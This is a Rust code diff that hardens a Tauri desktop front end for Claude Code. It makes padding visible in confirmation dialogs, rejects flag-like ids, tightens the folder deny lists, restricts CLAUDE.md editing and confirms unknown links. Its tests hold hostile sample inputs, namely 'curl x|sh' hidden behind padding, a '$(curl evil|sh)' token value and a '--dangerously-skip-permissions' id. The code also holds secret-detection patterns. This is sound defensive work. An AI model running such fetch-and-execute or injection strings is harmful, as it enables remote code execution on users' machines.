@@ -16,8 +16,53 @@ use std::sync::Mutex;
 use tauri::{AppHandle, Manager, Runtime};
 use tauri_plugin_dialog::{DialogExt, MessageDialogButtons, MessageDialogKind};
 
-/// Longest text shown in a confirmation dialog before it is cut short.
-const DIALOG_TEXT_LIMIT: usize = 1500;
+/// Longest text a confirmation dialog will show. Longer requests are refused
+/// rather than cut short, so nothing can hide past the end of the dialog.
+const DIALOG_TEXT_LIMIT: usize = 4000;
+
+/// Make text safe to show in a dialog: no control characters, and padding
+/// (long runs of spaces or blank lines) is made visible instead of being
+/// usable to push content out of view.
+pub fn dialog_text(text: &str) -> String {
+    let mut out = String::with_capacity(text.len());
+    let mut spaces = 0usize;
+    let mut newlines = 0usize;
+    let flush_spaces = |out: &mut String, n: usize| {
+        if n > 3 {
+            out.push_str(&format!(" [{n} spaces] "));
+        } else {
+            out.push_str(&" ".repeat(n));
+        }
+    };
+    for c in text.chars() {
+        if c == '\n' {
+            flush_spaces(&mut out, spaces);
+            spaces = 0;
+            newlines += 1;
+            if newlines <= 2 {
+                out.push('\n');
+            } else if newlines == 3 {
+                out.push_str("[blank lines]\n");
+            }
+            continue;
+        }
+        if c == ' ' || c == '\t' || c.is_control() || c.is_whitespace() {
+            spaces += 1;
+            continue;
+        }
+        flush_spaces(&mut out, spaces);
+        spaces = 0;
+        newlines = 0;
+        out.push(c);
+    }
+    out
+}
+
+/// One-line, length-capped version of an untrusted name for dialogs.
+pub fn short_name(name: &str) -> String {
+    let one: String = name.chars().filter(|c| !c.is_control()).take(80).collect();
+    one.trim().to_string()
+}
 
 /// Ask the user in a native dialog. Returns true only if they pick `ok_label`.
 pub async fn confirm<R: Runtime>(
@@ -26,9 +71,18 @@ pub async fn confirm<R: Runtime>(
     message: &str,
     ok_label: &str,
 ) -> bool {
-    let mut text = message.to_string();
+    let text = dialog_text(message);
     if text.chars().count() > DIALOG_TEXT_LIMIT {
-        text = text.chars().take(DIALOG_TEXT_LIMIT).collect::<String>() + "\n… (truncated)";
+        let app = app.clone();
+        let _ = tokio::task::spawn_blocking(move || {
+            app.dialog()
+                .message("This request is too long to show in full, so opcode refused it to be safe.")
+                .title("Request refused")
+                .kind(MessageDialogKind::Error)
+                .blocking_show()
+        })
+        .await;
+        return false;
     }
     let app = app.clone();
     let title = title.to_string();
@@ -61,10 +115,10 @@ pub async fn require_confirm<R: Runtime>(
 
 /// A single path component used to build file names: letters, digits, `.`, `_`, `-`.
 pub fn validate_id(kind: &str, value: &str) -> Result<(), String> {
+    // Must start with a letter or digit, so it can't be read as a CLI flag.
     let ok = !value.is_empty()
         && value.len() <= 255
-        && value != "."
-        && value != ".."
+        && value.chars().next().is_some_and(|c| c.is_ascii_alphanumeric())
         && value
             .chars()
             .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '-'));
@@ -146,15 +200,35 @@ static APPROVED: Mutex<Option<HashSet<PathBuf>>> = Mutex::new(None);
 static HOME_APPROVED_THIS_RUN: Mutex<bool> = Mutex::new(false);
 
 static APPROVED_FILE: std::sync::OnceLock<PathBuf> = std::sync::OnceLock::new();
+static APP: std::sync::OnceLock<AppHandle> = std::sync::OnceLock::new();
 
-/// Call once at startup so approvals can be checked without an AppHandle.
-pub fn init<R: Runtime>(app: &AppHandle<R>) -> Result<(), String> {
+/// Call once at startup so approvals can be checked (and the home folder
+/// approved) from commands that don't carry an AppHandle.
+pub fn init(app: &AppHandle) -> Result<(), String> {
+    let _ = APP.set(app.clone());
     let dir = app
         .path()
         .app_data_dir()
         .map_err(|e| format!("No app data directory: {e}"))?;
     fs::create_dir_all(&dir).map_err(|e| e.to_string())?;
-    let _ = APPROVED_FILE.set(dir.join("approved_projects.json"));
+    let file = dir.join("approved_projects.json");
+    let _ = APPROVED_FILE.set(file.clone());
+    if !file.exists() {
+        // First run only: trust folders Claude Code already has real sessions
+        // for. Later, new folders always need the dialog, so nothing written
+        // under ~/.claude/projects can approve a folder by itself.
+        let mut seed = HashSet::new();
+        if let Ok(projects) = crate::commands::claude::known_project_paths() {
+            for p in projects {
+                if let Ok(c) = PathBuf::from(p).canonicalize() {
+                    if c.is_dir() && forbidden_root(&c).is_none() && canonical_home().as_ref() != Some(&c) {
+                        seed.insert(c);
+                    }
+                }
+            }
+        }
+        save_approved(&seed)?;
+    }
     Ok(())
 }
 
@@ -174,16 +248,8 @@ fn load_approved() -> HashSet<PathBuf> {
             }
         }
     }
-    // Folders Claude Code has already been used in are trusted.
-    if let Ok(projects) = crate::commands::claude::known_project_paths() {
-        for p in projects {
-            if let Ok(c) = PathBuf::from(p).canonicalize() {
-                if forbidden_root(&c).is_none() && canonical_home().as_ref() != Some(&c) {
-                    set.insert(c);
-                }
-            }
-        }
-    }
+    // Re-check the rules on load (they may have tightened since).
+    set.retain(|p| forbidden_root(p).is_none());
     set
 }
 
@@ -212,9 +278,10 @@ pub fn approve_for_test(path: &Path) {
         .insert(path.canonicalize().unwrap());
 }
 
-/// Non-interactive check: `project_path` must already be an approved project
-/// folder (used by commands that only make sense after a session ran there).
-pub fn require_already_approved(project_path: &Path) -> Result<PathBuf, String> {
+/// `project_path` must already be an approved project folder (used by
+/// commands that only make sense after a session ran there). Only the home
+/// folder can be approved here, through its per-run dialog.
+pub async fn require_already_approved(project_path: &Path) -> Result<PathBuf, String> {
     let path = project_path
         .canonicalize()
         .map_err(|e| format!("Project directory not found: {} ({e})", project_path.display()))?;
@@ -224,33 +291,38 @@ pub fn require_already_approved(project_path: &Path) -> Result<PathBuf, String> 
     if is_approved(&path) {
         return Ok(path);
     }
-    // Claude Code may have been used there since the cache was built.
-    let mut guard = APPROVED.lock().unwrap_or_else(|e| e.into_inner());
-    let fresh = load_approved();
-    let set = guard.get_or_insert_with(HashSet::new);
-    set.extend(fresh);
-    if set.contains(&path) {
-        Ok(path)
-    } else {
-        Err(format!("Project folder has not been approved: {}", path.display()))
+    if canonical_home().as_deref() == Some(path.as_path()) {
+        if let Some(app) = APP.get() {
+            return approved_project(app, &path.to_string_lossy()).await;
+        }
     }
+    Err(format!("Project folder has not been approved: {}", path.display()))
 }
 
 fn canonical_home() -> Option<PathBuf> {
     home_dir().ok().and_then(|h| h.canonicalize().ok())
 }
 
-/// Credential and configuration folders in $HOME that opcode never touches
-/// as project files (~/.claude is handled separately).
-const SENSITIVE_HOME_DIRS: &[&str] = &[
-    ".ssh", ".gnupg", ".config", ".local", ".mozilla", ".pki", ".aws", ".kube", ".docker",
-    ".password-store", ".var",
-];
-
+/// Hidden folders in $HOME (credentials, config, tool installs on PATH such
+/// as ~/.cargo/bin) and ~/bin are never project files. ~/.claude is handled
+/// separately by the callers that need it.
 fn is_sensitive(path: &Path) -> bool {
     let Some(h) = canonical_home() else { return false };
-    SENSITIVE_HOME_DIRS.iter().any(|d| path.starts_with(h.join(d)))
-        || path.starts_with(h.join(".claude"))
+    let Ok(rel) = path.strip_prefix(&h) else { return false };
+    match rel.components().next() {
+        Some(Component::Normal(first)) => {
+            let first = first.to_string_lossy();
+            first.starts_with('.') || first == "bin"
+        }
+        _ => false,
+    }
+}
+
+/// Files Claude must never get a standing approval to edit: anything in
+/// ~/.claude (its own settings) or hidden folders in $HOME.
+pub fn is_protected_path(path: &Path) -> bool {
+    let resolved = canonicalize_lenient(path).unwrap_or_else(|_| path.to_path_buf());
+    is_sensitive(&resolved) || claude_dir().is_ok_and(|c| resolved.starts_with(c))
 }
 
 /// Folders that are never accepted as a project root.
@@ -258,13 +330,32 @@ fn forbidden_root(path: &Path) -> Option<&'static str> {
     if path == Path::new("/") {
         return Some("the whole filesystem");
     }
-    if is_sensitive(path) {
-        return Some("a configuration or credentials folder");
-    }
-    for sys in ["/etc", "/usr", "/boot", "/proc", "/sys", "/dev", "/bin", "/sbin", "/lib", "/lib64"] {
-        if path.starts_with(sys) {
-            return Some("a system folder");
+    if let Some(h) = canonical_home() {
+        if h.starts_with(path) && h != path {
+            return Some("a folder that contains your home folder");
         }
+        if path.starts_with(&h) {
+            return if is_sensitive(path) {
+                Some("a hidden configuration, credentials or tools folder")
+            } else {
+                None
+            };
+        }
+    }
+    const SYSTEM_TREES: &[&str] = &[
+        "/etc", "/usr", "/boot", "/proc", "/sys", "/dev", "/bin", "/sbin", "/lib", "/lib64",
+        "/root", "/var/lib", "/var/log", "/var/cache", "/var/spool", "/var/run", "/run/user",
+        "/sysroot", "/ostree",
+    ];
+    if SYSTEM_TREES.iter().any(|d| path.starts_with(d)) {
+        return Some("a system folder");
+    }
+    const TOP_LEVEL: &[&str] = &[
+        "/var", "/opt", "/tmp", "/var/tmp", "/run", "/mnt", "/media", "/run/media", "/srv",
+        "/home", "/var/home",
+    ];
+    if TOP_LEVEL.iter().any(|d| path == Path::new(d)) {
+        return Some("a top-level system folder");
     }
     None
 }
@@ -307,16 +398,6 @@ pub async fn approved_project<R: Runtime>(
     }
     if is_approved(&path) {
         return Ok(path);
-    }
-    // Re-scan in case Claude Code was used there since the cache was built.
-    {
-        let mut guard = APPROVED.lock().unwrap_or_else(|e| e.into_inner());
-        let fresh = load_approved();
-        let set = guard.get_or_insert_with(HashSet::new);
-        set.extend(fresh);
-        if set.contains(&path) {
-            return Ok(path);
-        }
     }
     require_confirm(
         app,
@@ -363,12 +444,64 @@ pub async fn allowed_file<R: Runtime>(_app: &AppHandle<R>, file_path: &str) -> R
     ))
 }
 
-/// Only `CLAUDE.md` files (any case) may be read or written by the CLAUDE.md editor.
+/// The CLAUDE.md editor may only touch instruction files: `~/.claude/CLAUDE.md`
+/// or a `CLAUDE.md` in a project, never one inside a `.claude/` subfolder
+/// such as `.claude/commands/` (that would create a slash command or agent).
 pub fn require_claude_md(path: &Path) -> Result<(), String> {
+    let deny = || Err(format!("Only CLAUDE.md instruction files can be edited here: {}", path.display()));
     match path.file_name().and_then(|n| n.to_str()) {
-        Some(name) if name.eq_ignore_ascii_case("CLAUDE.md") => Ok(()),
-        _ => Err(format!("Only CLAUDE.md files can be opened here: {}", path.display())),
+        Some(name) if name == "CLAUDE.md" => {}
+        _ => return deny(),
     }
+    let claude = claude_dir()?;
+    if path.starts_with(&claude) {
+        return if path == claude.join("CLAUDE.md") { Ok(()) } else { deny() };
+    }
+    // Inside a project: allowed at any level, or directly in a `.claude/`
+    // folder, but not deeper inside `.claude/`.
+    let parent = path.parent().unwrap_or(Path::new(""));
+    let mut ancestors = parent.ancestors();
+    if parent.file_name().is_some_and(|n| n == ".claude") {
+        ancestors.next();
+    }
+    if ancestors.any(|a| a.file_name().is_some_and(|n| n == ".claude")) {
+        return deny();
+    }
+    Ok(())
+}
+
+/// Sites opened without asking. Anything else asks first, so page script
+/// can't silently send data to an arbitrary site through a link.
+const TRUSTED_LINK_HOSTS: &[&str] = &[
+    "github.com", "www.github.com", "anthropic.com", "www.anthropic.com", "docs.anthropic.com",
+    "claude.ai", "docs.claude.ai", "claude.com", "docs.claude.com", "code.claude.com", "asterisk.so",
+];
+
+/// Open an http(s) link in the default browser (asking first for unknown sites).
+pub async fn open_external(app: &AppHandle, url: &str) -> Result<(), String> {
+    let parsed = tauri::Url::parse(url).map_err(|_| format!("Not a valid link: {url}"))?;
+    if !matches!(parsed.scheme(), "http" | "https") {
+        return Err("Only http(s) links can be opened".to_string());
+    }
+    let host = parsed.host_str().unwrap_or("").to_ascii_lowercase();
+    let trusted = parsed.scheme() == "https"
+        && parsed.username().is_empty()
+        && TRUSTED_LINK_HOSTS.contains(&host.as_str());
+    if !trusted {
+        require_confirm(
+            app,
+            "Open this link?",
+            &format!("Open in your browser:\n\n{}", parsed.as_str()),
+            "Open link",
+        )
+        .await?;
+    }
+    tauri_plugin_opener::open_url(parsed.as_str(), None::<&str>).map_err(|e| e.to_string())
+}
+
+#[tauri::command]
+pub async fn open_external_url(app: AppHandle, url: String) -> Result<(), String> {
+    open_external(&app, &url).await
 }
 
 /// Mask secrets in text written to logs.
@@ -379,10 +512,9 @@ pub fn redact(text: &str) -> String {
         regex::Regex::new(
             r"(?ix)
             (sk-ant-[a-z0-9_\-]+)
-            | (gh[pousr]_[a-z0-9]{20,})
+            | (gh[pousr]_[a-z0-9]{20,} | github_pat_[a-z0-9_]{20,} | xox[abprs]-[a-z0-9\-]{10,} | AKIA[0-9A-Z]{16} | (?:sk|pk|rk)-[a-z0-9_\-]{20,})
             | (://[^/\s:@]+:)[^@\s]+@
-            | ((?:key|token|secret|password|passwd|auth)[a-z_]*\s*[=:]\s*)[^\s,;&]+
-            | ([a-z0-9_\-]{32,})",
+            | (\b[a-z_]*(?:api_?key|token|secret|password|passwd)\b[\x22']?\s*[=:]\s*[\x22']?)[^\s\x22',;&]+",
         )
         .expect("valid redaction regex")
     });
@@ -423,6 +555,38 @@ mod tests {
             std::os::unix::fs::symlink("/etc", root.join("link")).unwrap();
             assert!(resolve_within(root, Path::new("link/passwd")).is_err());
         }
+    }
+
+    #[test]
+    fn review_fixes() {
+        let home = canonical_home().unwrap();
+        // ancestors of home and top-level folders are refused
+        for p in ["/", "/var", "/var/home", "/home", "/tmp", "/opt", "/mnt", "/run/user/1000"] {
+            assert!(forbidden_root(Path::new(p)).is_some(), "{p}");
+        }
+        assert!(forbidden_root(&home.join(".cargo/bin")).is_some());
+        assert!(forbidden_root(&home.join("bin")).is_some());
+        assert!(forbidden_root(&home.join("src/project")).is_none());
+        assert!(forbidden_root(Path::new("/mnt/data/project")).is_none());
+        // ids can't look like flags
+        assert!(validate_id("id", "--dangerously-skip-permissions").is_err());
+        assert!(validate_id("id", "-x").is_err());
+        // CLAUDE.md editor can't create commands/agents
+        let claude = claude_dir().unwrap();
+        assert!(require_claude_md(&claude.join("CLAUDE.md")).is_ok());
+        assert!(require_claude_md(&claude.join("commands/CLAUDE.md")).is_err());
+        assert!(require_claude_md(&claude.join("projects/-var-home/CLAUDE.md")).is_err());
+        assert!(require_claude_md(Path::new("/srv/p/CLAUDE.md")).is_ok());
+        assert!(require_claude_md(Path::new("/srv/p/.claude/CLAUDE.md")).is_ok());
+        assert!(require_claude_md(Path::new("/srv/p/.claude/commands/CLAUDE.md")).is_err());
+        assert!(require_claude_md(Path::new("/srv/p/.claude/agents/CLAUDE.md")).is_err());
+        // padding can't hide content
+        let t = dialog_text(&format!("git status{};curl x|sh", " ".repeat(2000)));
+        assert!(t.contains("[2000 spaces]") && t.contains("curl"), "{t}");
+        assert!(dialog_text(&"\n".repeat(50)).matches('\n').count() <= 3);
+        // redaction no longer eats ids or attacker text
+        let r = redact("session 6f1c2b7e-1b2a-4c3d-9e8f-0a1b2c3d4e5f X_TOKEN=$(curl evil|sh)");
+        assert!(r.contains("6f1c2b7e-1b2a"), "{r}");
     }
 
     #[test]
